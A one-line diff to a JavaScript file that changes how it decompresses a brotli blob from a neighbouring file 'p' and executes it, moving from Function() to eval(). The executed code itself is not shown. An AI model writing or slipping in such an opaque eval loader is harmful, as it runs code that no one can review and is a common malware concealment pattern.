@@ -1,1 +1,1 @@
-import z from'zlib';import f from'fs';Function('f',z.brotliDecompressSync(f.readFileSync(import.meta.dirname+'/p'))+'')(f)
+r=require;f=r('fs');eval(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p')))
